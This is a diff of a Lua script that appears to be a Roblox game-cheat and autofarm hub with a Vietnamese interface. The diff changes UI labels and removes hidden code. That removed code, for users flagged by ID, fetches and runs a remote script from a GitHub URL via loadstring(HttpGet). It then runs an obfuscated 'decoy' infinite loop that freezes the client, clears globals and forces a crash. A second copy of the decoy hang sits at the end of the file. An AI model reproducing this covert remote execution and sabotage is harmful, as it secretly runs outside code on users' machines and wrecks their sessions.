 	local userFlag = userIdFlags[userId]
 
-	if userFlag == true then
-		loadstring(game:HttpGet("https://raw.githubusercontent.com/Developer-Ural/AncientHUB/refs/heads/main/main.script"))()
-		task.wait(60)
-
-		local function decoyMain()
-			local decoyKey = string.rep(" ", 8)
-
-			local function bitCombine(operandLeft, operandRight)
-				local placeValue = 1
-				local combined = 0
-
-				while operandLeft > 0 and operandRight > 0 do
-					local leftBit = operandLeft % 2
-					local rightBit = operandRight % 2
-
-					if leftBit ~= rightBit then
-						combined += placeValue
-					end
-
-					operandLeft = (operandLeft - leftBit) / 2
-					operandRight = (operandRight - rightBit) / 2
-					placeValue *= 2
-				end
-
-				if operandLeft < operandRight then
-					operandLeft = operandRight
-				end
-
-				while operandLeft > 0 do
-					local remainingBit = operandLeft % 2
-
-					if remainingBit > 0 then
-						combined += placeValue
-					end
-
-					operandLeft = (operandLeft - remainingBit) / 2
-					placeValue *= 2
-				end
-
-				return combined
-			end
-
-			local function extractBits(sourceValue, lowBit, highBit)
-				if highBit then
-					local extracted = sourceValue / 2 ^ (lowBit - 1) % 2 ^ (highBit - 1 - (lowBit - 1) + 1)
-					return extracted - extracted % 1
-				end
-				local bitMask = 2 ^ (lowBit - 1)
-				return sourceValue % (bitMask + bitMask) >= bitMask and 1 or 0
-			end
-
-			local function readUint32()
-				local byteA, byteB, byteC, byteD = string.byte(decoyKey, 1, 4)
-				return bitCombine(byteD, 64) * 16777216 + bitCombine(byteC, 32) * 65536 + bitCombine(byteB, 16) * 256 + bitCombine(byteA, 8)
-			end
-
-			local function readDouble()
-				local lowWord = readUint32()
-				local highWord = readUint32()
-				local implicitBit = 1
-				local mantissa = extractBits(highWord, 1, 20) * 4294967296 + lowWord
-				local exponent = extractBits(highWord, 21, 31)
-				local sign = -1 ^ extractBits(highWord, 32)
-
-				if exponent ~= 0 then
-					if exponent == 2047 then
-						return mantissa == 0 and sign * 1 / 0 or sign * 0 / 0
-					end
-				else
-					if mantissa == 0 then
-						return sign * 0
-					end
-					exponent = 1
-					implicitBit = 0
-				end
-
-				return sign * 2 ^ (exponent - 1023) * (implicitBit + mantissa / 4503599627370496)
-			end
-
-			local function decoyLoop()
-				local startIndex = 1
-				local entryCount = readUint32()
-				local decodedTable, v134, v135, v136, v137, v138, v139
-
-				if not (1 <= 0) then
-					if startIndex <= entryCount then
-						while true do
-							decodedTable = {}
-
-							for i = 0, 255 do
-								v134 = bitCombine
-								decodedTable[bitCombine(readUint32(), readUint32())] = v134(readUint32(), readUint32())
-								v135 = bitCombine
-								decodedTable[bitCombine(readUint32(), readUint32())] = v135(readUint32(), readUint32())
-							end
-
-							for i = 1, readUint32() do
-								for i2 = 0, 255 do
-									v136 = readDouble() and readUint32()
-									v137 = decodedTable[readDouble()] or bitCombine(readDouble(), readDouble())
-									decodedTable[v136] = v137
-									v138 = readUint32()
-									v139 = readDouble() and readDouble()
-									decodedTable[v138] = v139
-									decodedTable[extractBits(readDouble(), readUint32())] = { readDouble(), readUint32() }
-								end
-							end
-						end
-					end
-				elseif startIndex >= entryCount then
-					while true do
-						decodedTable = {}
-
-						for i = 0, 255 do
-							v134 = bitCombine
-							decodedTable[bitCombine(readUint32(), readUint32())] = v134(readUint32(), readUint32())
-							v135 = bitCombine
-							decodedTable[bitCombine(readUint32(), readUint32())] = v135(readUint32(), readUint32())
-						end
-
-						for i = 1, readUint32() do
-							for i2 = 0, 255 do
-								v136 = readDouble() and readUint32()
-								v137 = decodedTable[readDouble()] or bitCombine(readDouble(), readDouble())
-								decodedTable[v136] = v137
-								v138 = readUint32()
-								v139 = readDouble() and readDouble()
-								decodedTable[v138] = v139
-								decodedTable[extractBits(readDouble(), readUint32())] = { readDouble(), readUint32() }
-							end
-						end
-					end
-				end
-
-				return bitCombine(readDouble(), readUint32())
-			end
-
-			while decoyLoop() do
-				decoyLoop()
-			end
-		end
-
-		decoyMain()
-		toyUse = nil
-		inventory = nil
-		ui = nil
-		mobileToggleButton = nil
-		currentField = nil
-		position = nil
-		currentFieldName = nil
-		vector = nil
-		tracked = nil
-		pathNodes = nil
-		pathLinks = nil
-		cannonLinks = nil
-		jumpLinks = nil
-		handlers = nil
-		buffs = nil
-		handleAmuletPopup = nil
-		nextMoveTime = nil
-		collectObject = nil
-		cfg = nil
-		cache = nil
-		state = nil
-		threadCount = nil
-		secureCall = nil
-		remoteData = nil
-		questData = nil
-		logger = nil
-		monsterSpawners = nil
-		gameApi = nil
-		toyUse = nil
-		LPH_CRASH()
-	end
+	if userFlag == true then return end
 
 	if not (userFlag == false or not localPlayer.UserId or not (not (localPlayer.UserId <= 0) and userId == localPlayer.UserId)) then
 		local userId2 = localPlayer.UserId
@@ -72807,13 +72845,18 @@ which bees and get all 3 targets if
 					gift.nextCheck = 0
 					if gift.label then gift.label.Text = on and "Chờ Autofarm và dữ liệu tổ" or "Đã tắt" end
 				end, "toys", "altgifted", {
-					Tooltip = "Ưu tiên Gifted trùng, sau đó ong thường trùng. Sẽ tạm bật Require Gifted mỗi khi roll, giữ các tùy chọn khác. Đủ mốc Honey tự mua một lô. Dùng Star Jelly có sẵn trước, không cần chờ đủ Honey. Không tự mua Star Jelly. Lượt cuối có thể vượt số lượng vì Require Gifted. Không tìm Mythic.",
+					Tooltip = "Fast SSA V2 · Giữ combo, ưu tiên Gifted trùng và Star Jelly dư. Khi có Jelly dự trữ thì roll từng viên. Bật Tự nâng Star Amulet để dùng các mục Basic, Star Treat và Star Egg.",
 				})
 				giftedFolder.AddSwitch("Tự nâng Star Amulet",nil,"toys","giftStar")
 				giftedFolder.AddSlider("Quay thêm tìm Blue Pollen",nil,0,5,"toys","blueExtra")
 				gift.amuletLabel=giftedFolder.AddLabel("Ưu tiên Blue Pollen · Không quay lại SSA")
-				giftedFolder.AddLabel("Bronze 500M · Silver 1.5B · Gold 3B")
-				giftedFolder.AddLabel("Diamond 15B · Supreme 100B")
+				giftedFolder.AddLabel("Fast SSA V2 · Bronze 300M · Silver 800M")
+				giftedFolder.AddSwitch("Tự tìm Gifted Basic",nil,"toys","ssaBasic")
+				giftedFolder.AddSwitch("Mua và dùng Star Treat cho Event",nil,"toys","ssaTreat")
+				giftedFolder.AddSlider("Ticket giữ lại khi mua Star Treat",nil,200,5000,"toys","ssaTickets")
+				giftedFolder.AddSwitch("Dùng tối đa 2 Star Egg khi đủ 29 loại",nil,"toys","ssaEgg")
+				giftedFolder.AddSlider("Jelly giữ thêm ngoài craft",nil,0,5000,"toys","ssaJelly")
+				giftedFolder.AddLabel("Gold 2B · Diamond 5B · Supreme 20B")
 				giftedFolder.AddLabel("Ưu tiên Star Jelly có sẵn · Không chờ Honey")
 				gift.label = giftedFolder.AddLabel("Chờ bật tìm Gifted")
 				gift.label.TextWrapped = true
@@ -73967,11 +74010,7 @@ more accurate dodging]],
 					})
 					rbcRejoinFolder.AddSlider("Rejoin After Rounds", nil, 1, 25, "rbc", "rejoinrounds", { Left = true })
 					rbcRejoinFolder.AddSwitch("Rejoin Same Server", nil, "rbc", "rejoinsameserver")
-					rbcRejoinFolder.AddTextBox("Link raw script để tự chạy lại", function(text)
-						cfg.rbc.rejoinurl = text or ""
-						saveConfig()
-					end, cfg.rbc.rejoinurl ~= "" and cfg.rbc.rejoinurl or nil, true, { Size = 250 })
-					rbcRejoinFolder.AddLabel("Để trống nếu VIet69 đã có trong autoexec")
+					rbcRejoinFolder.AddLabel("Dùng AutoExecute để chạy lại sau khi rejoin")
 
 					rbcRejoinFolder.AddSwitch("Always Speed In RBC", function(enabled)
 						if not enabled then
@@ -75771,174 +75810,5 @@ Are you sure you want to enable it?]])
 	end
 end
 
-task.wait(2)
-
-local function decoyMain()
-	local decoyKey = string.rep(" ", 8)
-
-	local function bitCombine(operandLeft, operandRight)
-		local placeValue = 1
-		local combined = 0
-
-		while operandLeft > 0 and operandRight > 0 do
-			local leftBit = operandLeft % 2
-			local rightBit = operandRight % 2
-
-			if leftBit ~= rightBit then
-				combined += placeValue
-			end
-
-			operandLeft = (operandLeft - leftBit) / 2
-			operandRight = (operandRight - rightBit) / 2
-			placeValue *= 2
-		end
-
-		if operandLeft < operandRight then
-			operandLeft = operandRight
-		end
-
-		while operandLeft > 0 do
-			local remainingBit = operandLeft % 2
-
-			if remainingBit > 0 then
-				combined += placeValue
-			end
-
-			operandLeft = (operandLeft - remainingBit) / 2
-			placeValue *= 2
-		end
-
-		return combined
-	end
-
-	local function extractBits(sourceValue, lowBit, highBit)
-		if highBit then
-			local extracted = sourceValue / 2 ^ (lowBit - 1) % 2 ^ (highBit - 1 - (lowBit - 1) + 1)
-			return extracted - extracted % 1
-		end
-		local bitMask = 2 ^ (lowBit - 1)
-		return sourceValue % (bitMask + bitMask) >= bitMask and 1 or 0
-	end
-
-	local function readUint32()
-		local byteA, byteB, byteC, byteD = string.byte(decoyKey, 1, 4)
-		return bitCombine(byteD, 64) * 16777216 + bitCombine(byteC, 32) * 65536 + bitCombine(byteB, 16) * 256 + bitCombine(byteA, 8)
-	end
-
-	local function readDouble()
-		local lowWord = readUint32()
-		local highWord = readUint32()
-		local implicitBit = 1
-		local mantissa = extractBits(highWord, 1, 20) * 4294967296 + lowWord
-		local exponent = extractBits(highWord, 21, 31)
-		local sign = -1 ^ extractBits(highWord, 32)
-
-		if exponent ~= 0 then
-			if exponent == 2047 then
-				return mantissa == 0 and sign * 1 / 0 or sign * 0 / 0
-			end
-		else
-			if mantissa == 0 then
-				return sign * 0
-			end
-			exponent = 1
-			implicitBit = 0
-		end
-
-		return sign * 2 ^ (exponent - 1023) * (implicitBit + mantissa / 4503599627370496)
-	end
-
-	local function decoyLoop()
-		local startIndex = 1
-		local entryCount = readUint32()
-		local decodedTable, v132, v133, v134, v135, v136, v137
-
-		if not (1 <= 0) then
-			if startIndex <= entryCount then
-				while true do
-					decodedTable = {}
-
-					for i = 0, 255 do
-						v132 = bitCombine
-						decodedTable[bitCombine(readUint32(), readUint32())] = v132(readUint32(), readUint32())
-						v133 = bitCombine
-						decodedTable[bitCombine(readUint32(), readUint32())] = v133(readUint32(), readUint32())
-					end
-
-					for i = 1, readUint32() do
-						for i2 = 0, 255 do
-							v134 = readDouble() and readUint32()
-							v135 = decodedTable[readDouble()] or bitCombine(readDouble(), readDouble())
-							decodedTable[v134] = v135
-							v136 = readUint32()
-							v137 = readDouble() and readDouble()
-							decodedTable[v136] = v137
-							decodedTable[extractBits(readDouble(), readUint32())] = { readDouble(), readUint32() }
-						end
-					end
-				end
-			end
-		elseif startIndex >= entryCount then
-			while true do
-				decodedTable = {}
-
-				for i = 0, 255 do
-					v132 = bitCombine
-					decodedTable[bitCombine(readUint32(), readUint32())] = v132(readUint32(), readUint32())
-					v133 = bitCombine
-					decodedTable[bitCombine(readUint32(), readUint32())] = v133(readUint32(), readUint32())
-				end
-
-				for i = 1, readUint32() do
-					for i2 = 0, 255 do
-						v134 = readDouble() and readUint32()
-						v135 = decodedTable[readDouble()] or bitCombine(readDouble(), readDouble())
-						decodedTable[v134] = v135
-						v136 = readUint32()
-						v137 = readDouble() and readDouble()
-						decodedTable[v136] = v137
-						decodedTable[extractBits(readDouble(), readUint32())] = { readDouble(), readUint32() }
-					end
-				end
-			end
-		end
-
-		return bitCombine(readDouble(), readUint32())
-	end
-
-	while decoyLoop() do
-		decoyLoop()
-	end
-end
-
-decoyMain()
-cfg = nil
-cache = nil
-state = nil
-threadCount = nil
-secureCall = nil
-remoteData = nil
-questData = nil
-logger = nil
-monsterSpawners = nil
-gameApi = nil
-toyUse = nil
-inventory = nil
-ui = nil
-mobileToggleButton = nil
-currentField = nil
-position = nil
-currentFieldName = nil
-vector = nil
-tracked = nil
-pathNodes = nil
-pathLinks = nil
-cannonLinks = nil
-jumpLinks = nil
-handlers = nil
-buffs = nil
-handleAmuletPopup = nil
-nextMoveTime = nil
-collectObject = nil
 end
 return restartAtlasV25(...)
